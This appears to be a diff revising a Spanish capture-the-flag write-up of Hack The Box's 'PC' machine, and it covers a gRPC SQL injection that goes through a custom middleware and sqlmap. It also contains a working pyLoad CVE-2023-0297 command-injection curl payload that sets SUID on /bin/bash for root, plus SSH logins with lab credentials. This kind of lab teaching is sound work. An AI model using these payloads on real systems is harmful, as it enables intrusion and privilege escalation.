@@ -1,21 +1,21 @@
 ---
-title: 'Writeup - Maquina "PC" HackTheBox'
-description: 'Resolución paso a paso de la maquina "PC" de HackTheBox'
+title: 'Writeup - Máquina «PC» de Hack The Box'
+description: 'Resolución paso a paso de la máquina «PC» de Hack The Box.'
 publishedAt: '2023-07-10'
 readTimeMinutes: 23
 category: 'WriteUp'
 tags: [HackTheBox, gRPC, Python, Linux]
-image: '/img/blog/writeups/pc/pc.webp'
+image: './pc.webp'
 featured: false
 ---
 
-Los **######** significan que la información en esas secciones se omitió por fines prácticos.
+La marca **######** indica que se omitió información por motivos prácticos.
 
 ## Enumeración remota
 
 ### Puertos
 
-Primero debemos ver si el host está encendido haciendo un ping.
+Primero se comprueba con un ping si el host responde.
 
 ```bash
 $ ping -c 1 10.10.11.214
@@ -27,7 +27,7 @@ PING 10.10.11.214 (10.10.11.214) 56(84) bytes of data.
 rtt min/avg/max/mdev = 225.810/225.810/225.810/0.000 ms
 ```
 
-Luego escaneamos los puertos en la maquina, es recomendable colocar el parametro `-Pn` para forzar el escaneo, ya que normalmente hace un descubrimiento de host y al usar una **VPN** posiblemente no detecte el host.
+A continuación, se escanean los puertos de la máquina. En este caso se utiliza el parámetro `-Pn` para omitir la detección previa del host, ya que esta puede fallar al usar una **VPN**.
 
 ```bash
 $ nmap 10.10.11.214 -Pn
@@ -40,7 +40,7 @@ PORT   STATE SERVICE
 Nmap done: 1 IP address (1 host up) scanned in 16.40 seconds
 ```
 
-El escaneo básico no siempre es de mucha ayuda, lo mejor al estar en un CTF es enumerar los **65535** puertos existentes para TCP, pero sería muy lento solo agregando `-p1-65535`, una solución es agregar los **templates** de tiempo y rendimiento con `-T`; al ser un entorno controlado podemos usar la máxima que en este caso es `5`. Agregaremos la opción `-A` para que a medida detecte puertos abiertos trate de detectar el OS, la version del servicio que corre por el puerto, ejecución de algunos scripts básicos para reconocimiento y un traceroute.
+El escaneo básico aporta poca información en este CTF. El análisis abarca los **65 535** puertos TCP con `-p1-65535`. Dado que se trata de un entorno controlado, se utiliza la plantilla de temporización `-T` con el valor `5`. La opción `-A` incluye la detección del sistema operativo y de las versiones de los servicios, la ejecución de scripts básicos de reconocimiento y el trazado de la ruta.
 
 ```bash
 $ nmap -p1-65535 -A -T5 10.10.11.214 -Pn
@@ -59,7 +59,7 @@ PORT      STATE SERVICE VERSION
 ######
 ```
 
-Hay un puerto abierto que no reconoce `nmap`, en estos casos lo recomendable es usar `netcat`, ya sea el **Tradicional**, **OpenBSD** o de `nmap` para conectarnos y obtener algo de información.
+Hay un puerto abierto cuyo servicio `nmap` no reconoce. En estos casos se puede obtener más información con `netcat`, ya sea con la versión tradicional, la de **OpenBSD** o la variante de `nmap`.
 
 ```bash
 $ nc -nv 10.10.11.214 50051
@@ -68,16 +68,16 @@ Ncat: Connected to 10.10.11.214:50051.
 ???
 ```
 
-Al conectarnos se muestran tres interrogantes y pasado un tiempo recibiremos lo siguiente:
+Al establecer la conexión, aparecen tres signos de interrogación y, al cabo de un tiempo, se recibe el siguiente mensaje:
 
 * `@Did not receive HTTP/2 settings before handshake timeout`
 
-Al buscar información relacionada con este **"error"**, el primer resultado habla de algo relacionado a **gRPC** y **HTTP/2**.
-![http2 error netcat conection](/img/blog/writeups/pc/http2-error.webp)
+El primer resultado de la búsqueda sobre este **error** lo relaciona con **gRPC** y **HTTP/2**.
+![Error de HTTP/2 en la conexión con Netcat](./http2-error.webp)
 
 ### gRPC
 
-En la página web del servicio [grpc.io](https://grpc.io/) podemos ver que efectivamente usa **HTTP/2** en su comunicación, sin embargo, no es posible usar un navegador web o herramientas como `curl` para comunicarnos con él, pero sí su variante llamada [grpcurl](https://github.com/fullstorydev/grpcurl). También podemos usar [Postman](https://www.postman.com/downloads/) o [gRPC UI](https://github.com/fullstorydev/grpcui).
+La página del servicio [grpc.io](https://grpc.io/) confirma que utiliza **HTTP/2**. En este caso, la comunicación con el servicio se realiza mediante [grpcurl](https://github.com/fullstorydev/grpcurl) en lugar de un navegador web o `curl`. Otras opciones son [Postman](https://www.postman.com/downloads/) y [gRPC UI](https://github.com/fullstorydev/grpcui).
 
 ```bash
 $ ./grpcurl -v -plaintext 10.10.11.214:50051 list
@@ -85,7 +85,7 @@ SimpleApp
 grpc.reflection.v1alpha.ServerReflection
 ```
 
-El servicio tiene un nombre **SimpleApp**, al igual que con Clases en POO tenemos métodos, los cuales podemos enumerar.
+El servicio se llama **SimpleApp** y, al igual que una clase en programación orientada a objetos, tiene métodos que se pueden enumerar.
 
 ```bash
 $ ./grpcurl -v -plaintext 10.10.11.214:50051 describe SimpleApp
@@ -97,7 +97,7 @@ service SimpleApp {
 }
 ```
 
-Existen tres métodos, el más interesante es el `getInfo`. Vamos a enumerar por partes, es decir, ver que contiene su **Request** y que contiene su **Response**.
+De los tres métodos, el más interesante es `getInfo`. A continuación, se examinan por separado el contenido de la solicitud (**Request**) y el de la respuesta (**Response**).
 
 ```bash
 $ ./grpcurl -v -plaintext 10.10.11.214:50051 describe .getInfoRequest
@@ -107,7 +107,7 @@ message getInfoRequest {
 }
 ```
 
-Tratemos de enviar data a ese campo `id` con el método `getInfo`.
+La prueba consiste en enviar datos al campo `id` del método `getInfo`.
 
 ```bash
 $ ./grpcurl -plaintext -d '{"id":"1"}' 10.10.11.214:50051 SimpleApp/getInfo
@@ -116,7 +116,7 @@ $ ./grpcurl -plaintext -d '{"id":"1"}' 10.10.11.214:50051 SimpleApp/getInfo
 }
 ```
 
-Nos pide un **cabecera de autorización**, ya hemos visto que existe un método **Login** y uno **Register**, por lo que podemos suponer que así obtendremos ese **token**, enumeremos.
+El servicio solicita una **cabecera de autorización**. Los métodos **Login** y **Register** podrían proporcionar el **token** necesario, por lo que se examinan a continuación.
 
 ```bash
 $ ./grpcurl -v -plaintext 10.10.11.214:50051 describe .RegisterUserRequest
@@ -136,7 +136,7 @@ message LoginUserRequest {
 }
 ```
 
-Tanto para **Login** como **Register** tenemos los campos `username` y `password`. Así que, primero nos registramos y luego nos logueamos.
+Tanto **Login** como **Register** incluyen los campos `username` y `password`. Primero se registra la cuenta y luego se inicia sesión.
 
 ```bash
 $ ./grpcurl -plaintext -d '{"username":"test", "password":"test1234"}' 10.10.11.214:50051 SimpleApp/RegisterUser
@@ -145,7 +145,7 @@ $ ./grpcurl -plaintext -d '{"username":"test", "password":"test1234"}' 10.10.11.
 }
 ```
 
-Una vez creada la cuenta, al loguearnos solo veremos la respuesta que dice `{"message": "Your id is 575."}`, pero necesitamos un **token**. Podemos usar la opción `-v` para activar el **verbose** y ver más información de la respuesta.
+Una vez creada la cuenta, la respuesta al iniciar sesión solo muestra `{"message": "Your id is 575."}`. Sin embargo, se necesita un **token**. La opción `-v` activa el modo detallado y muestra más información sobre la respuesta.
 
 ```bash
 $ ./grpcurl -v -plaintext -d '{"username":"test", "password":"test1234"}' 10.10.11.214:50051 SimpleApp/LoginUser
@@ -170,7 +170,7 @@ token: b'eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ1c2VyX2lkIjoidGVzdCIsImV4cCI6MT
 Sent 1 request and received 1 response
 ```
 
-Ahora sí ya vemos el token. Ahora lo usaremos para ver que hay en `getInfo`. Ese `id` que nos da, podemos usarlo para hacer las pruebas.
+Ahora el token aparece en la respuesta. La prueba de `getInfo` utiliza ese token y el `id` devuelto por el servicio.
 
 ```bash
 $ ./grpcurl -plaintext -H "token: eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ1c2VyX2lkIjoidGVzdCIsImV4cCI6MTY4NDg5NDY5MH0.5gYk1d4TAeoDL7TfQFBxMTmJ30-7bffbgoQBqF0-QEM" -d '{"id":"301"}' 10.10.11.214:50051 SimpleApp/getInfo
@@ -179,17 +179,17 @@ $ ./grpcurl -plaintext -H "token: eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ1c2VyX
 }
 ```
 
-Vemos que hay un mensaje, hay que tener cuidado, en este caso el usuario se borrará luego de un rato y necesitaremos registrarnos y loguearnos de nuevo.
+El servicio devuelve un mensaje. En este caso, la cuenta se elimina al cabo de un tiempo, por lo que es necesario registrarse e iniciar sesión de nuevo.
 
-## Usuario bajos privilegios
+## Usuario con privilegios limitados
 
 ### SQLi
 
-Cuando tenemos un **id** es común que exista una base de datos detrás, por lo que podemos probar **inyecciones SQL** para este servicio. En el backend se usa **SQLite**, sin embargo, enumerarlo de esta forma es tedioso, podemos usar `sqlmap` si usamos la herramienta basada en web para enumerar el **gRPC**, pero es mejor siempre practicar las habilidades de programación para resolver estos casos.
+La presencia de un **id** sugiere que el servicio podría consultar una base de datos. En este caso, el servidor utiliza **SQLite**. La enumeración manual resulta tediosa. Aunque es posible realizar pruebas de **inyección SQL** con `sqlmap` mediante una interfaz web para **gRPC**, en este ejercicio se opta por desarrollar un script.
 
-### MiddleWare
+### Middleware
 
-Programé un script, basado el [middleware](https://marcvspt.github.io/posts/middleware-para-sqli/#script-middleware-1) que desarrollé anteriormente en mí página web. Este permite comunicarme a través de **HTTP** a mi `localhost` y redirigir el tráfico al servicio **gRPC** de la máquina remota. La principal diferencia es la inclusion del **token de autorización**.
+El script se basa en el [middleware](https://marcvspt.github.io/posts/middleware-para-sqli/#script-middleware-1) descrito en un artículo anterior. Recibe tráfico **HTTP** en `localhost` y lo redirige al servicio **gRPC** de la máquina remota. La principal diferencia es la inclusión del **token de autorización**.
 
 ```python
 from http.server import SimpleHTTPRequestHandler
@@ -262,9 +262,9 @@ if __name__ == "__main__":
         pass
 ```
 
-Este software necesita las dependencias: `pip3 install grpcio grpcio-tools`. La primera para el **middleware** y la segunda para crear los archivos `pb2` y `pb2_grpc` apartir de un archivo `.proto`. Este último archivo, tiene los métodos del servicio, y se crea enumerandolo como hicimos al principio con `grpcurl` u otras herramientas.
+Las dependencias se instalan con `pip3 install grpcio grpcio-tools`. La primera se utiliza en el **middleware** y la segunda permite crear los archivos `pb2` y `pb2_grpc` a partir de un archivo `.proto`. Este último describe los métodos del servicio identificados al principio con `grpcurl` u otras herramientas.
 
-Debes llamarlo `simpleapp.proto`.
+En este ejemplo, el archivo se llama `simpleapp.proto`.
 
 ```proto
 syntax = "proto3";
@@ -302,19 +302,19 @@ message getInfoResponse {
 }
 ```
 
-Es necesario crear las dependencias; en forma de scripts y clases de **Python**, de donde se extraerán los métodos del servicio **gRPC**. Esto se hace apartir del `simpleapp.proto`.
+A partir de `simpleapp.proto` se generan los scripts y las clases de **Python** que proporcionan los métodos del servicio **gRPC**.
 
 ```bash
 $ python -m grpc_tools.protoc -I. --python_out=. --grpc_python_out=. simpleapp.proto
 ```
 
-Debemos ejecutar script en la ruta donde se crearon los archivos `.py` anteriores. La herramienta funciona con 3 argumentos obligatorios:
+El script se ejecuta en el directorio donde se crearon los archivos `.py` anteriores. La herramienta requiere tres argumentos:
 
 * `-p` o `--port` para el puerto del servicio **gRPC** remoto.
 * `-i` o `--ip` para la IP del servidor **gRPC** remoto.
-* `-t` o `--token` para configurar el token de autenticación para el metodo `getInfo`.
+* `-t` o `--token` para indicar el token de autenticación del método `getInfo`.
 
-El servicio **HTTP** local se inicia en el puerto `8181` por defecto, con `--lport` podemos cambiar este puerto.
+El servicio **HTTP** local se inicia por defecto en el puerto `8181`. Este puerto se puede cambiar con `--lport`.
 
 ```bash
 $ python3 middleware.py -p 50051 -i 10.10.11.214 -t "eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJ1c2VyX2lkIjoidGVzdCIsImV4cCI6MTY4NDg5NDY5MH0.5gYk1d4TAeoDL7TfQFBxMTmJ30-7bffbgoQBqF0-QEM"
@@ -323,7 +323,7 @@ $ python3 middleware.py -p 50051 -i 10.10.11.214 -t "eyJ0eXAiOiJKV1QiLCJhbGciOiJ
 ######
 ```
 
-Ahora podemos usar `sqlmap` para automatizar el proceso. En algunos casos vermeos errores en los logs del script, es normal debido a que herramienta está haciendo pruebas antes de comenzar el ataque.
+En esta etapa, `sqlmap` automatiza el proceso. Los registros del script pueden mostrar errores durante las pruebas preliminares de la herramienta.
 
 ```bash
 $ sqlmap -u "http://localhost:8181/?id=1" --batch --dump-all
@@ -358,7 +358,7 @@ Table: messages
 ######
 ```
 
-Trataremos de conectarnos con ese usuario **sau** y esa contraseña por **SSH**.
+A continuación, se prueba la conexión por **SSH** con el usuario **sau** y la contraseña obtenida.
 
 ```bash
 $ sshpass -p "HereIsYourPassWord1431" ssh sau@10.10.11.214
@@ -373,7 +373,7 @@ a14**************************592
 
 ### Enumeración local
 
-Una buena practica al hacer pentest y tener acceso a la consola del servidor es ver los puertos abiertos solo en la red local, en este caso podemos ver que esta el puerto `8000`.
+Durante una prueba de penetración, una vez que se tiene acceso a la consola del servidor, conviene revisar qué puertos están abiertos solo en la red local. En este caso aparece el puerto `8000`.
 
 ```bash
 sau@pc:~$ netstat -nat
@@ -386,15 +386,15 @@ tcp        0      0 0.0.0.0:9666            0.0.0.0:*               LISTEN
 #####
 ```
 
-### PyLoad service
+### Servicio pyLoad
 
-Podemos traerlo con **Port Fordwarding** a través del **SSH** a nuestra maquina. Convertiremos ese puerto `8000` en el puerto `80` para verlo de nuestro lado.
+En este ejemplo, el reenvío de puertos a través de **SSH** permite acceder al puerto remoto `8000` desde el puerto local `80`.
 
 ```bash
 $ sshpass -p "HereIsYourPassWord1431" ssh -L 80:127.0.0.1:8000 sau@10.10.11.214
 ```
 
-Ahora con nmap podemos hacer un escaneo especifico a este puerto.
+A continuación, se realiza un escaneo específico de este puerto con Nmap.
 
 ```bash
 $ nmap -A -p80 localhost
@@ -412,27 +412,27 @@ PORT   STATE SERVICE VERSION
 #####
 ```
 
-Parece ser un servicio web que tiene un **login**, haciendo pruebas podemos asegururar que este no es vulnerable a ningun tipo de bypassing.
+El servicio web presenta un formulario de inicio de sesión. Las pruebas realizadas no permitieron eludir la autenticación.
 
-![PyLoad service login](/img/blog/writeups/pc/pyload.webp)
+![Inicio de sesión en pyLoad](./pyload.webp)
 
 ### RCE
 
-Investigando más acerca de este servicio; especificamente de vulnerabilidades y exploits, encontramos un articulo donde nos explican que hay un [Remote Command Execution](https://huntr.dev/bounties/3fd606f7-83e1-4265-b083-2e1889a05e65/) en una ruta especifica y un [CVE](https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-0297) asignado. En sí la estructura para la inyección de comandos es `pyimport os;os.system("touch /tmp/pwnd");`, debe estar **URL encoded** para que funcione, podemos usar [CyberChef](https://gchq.github.io/CyberChef/) para ello, lo mejor es ejecutar un `chmod u+s /bin/bash` para evitar problemas en los envíos de shell reversa, este es el comando final hecho con `curl`.
+La investigación sobre las vulnerabilidades de este servicio llevó a un artículo sobre un caso de [ejecución remota de comandos](https://huntr.dev/bounties/3fd606f7-83e1-4265-b083-2e1889a05e65/) en una ruta específica y al [CVE](https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-0297) correspondiente. El ejemplo de inyección de comandos utiliza `pyimport os;os.system("touch /tmp/pwnd");` con codificación URL. Para ello se utiliza [CyberChef](https://gchq.github.io/CyberChef/). La petición final con `curl` incluye `chmod u+s /bin/bash` para evitar los problemas asociados al envío de una conexión inversa.
 
-Antes de ejecutarlo, podemos ver que la `bash` no es **SUID**.
+Antes de la ejecución, se observa que `bash` no tiene activado el bit **SUID**.
 
-![bash no SUID](/img/blog/writeups/pc/no-suid.webp)
+![Permisos de Bash sin el bit SUID](./no-suid.webp)
 
-El payload debemos ponerlo en el campo `jk` de la petición.
+El campo `jk` de la petición contiene la carga útil.
 
 ```bash
 sau@pc:~$ curl -i -s -k -X 'POST' -H 'Host: 127.0.0.1:8000' -H $'Content-Type: application/x-www-form-urlencoded' --data-binary 'package=xxx&crypted=AAAA&jk=pyimport%20os%3Bos%2Esystem%28%22chmod%20u%2Bs%20%2Fbin%2Fbash%22%29%3B&passwords=aaaa' 'http://127.0.0.1:8000/flash/addcrypted2'
 ```
 
-Ya es **SUID** la `bash`. Ahora solo ejecutamos `bash -p` para obtener una consola como el usuario propietario que es **root**.
+Tras la ejecución, `bash` tiene activado el bit **SUID**. En este caso, `bash -p` abre una consola con los privilegios del propietario del archivo, **root**.
 
-![bash SUID](/img/blog/writeups/pc/suid.webp)
+![Permisos de Bash con el bit SUID](./suid.webp)
 
 ```bash
 sau@pc:~$ bash -p
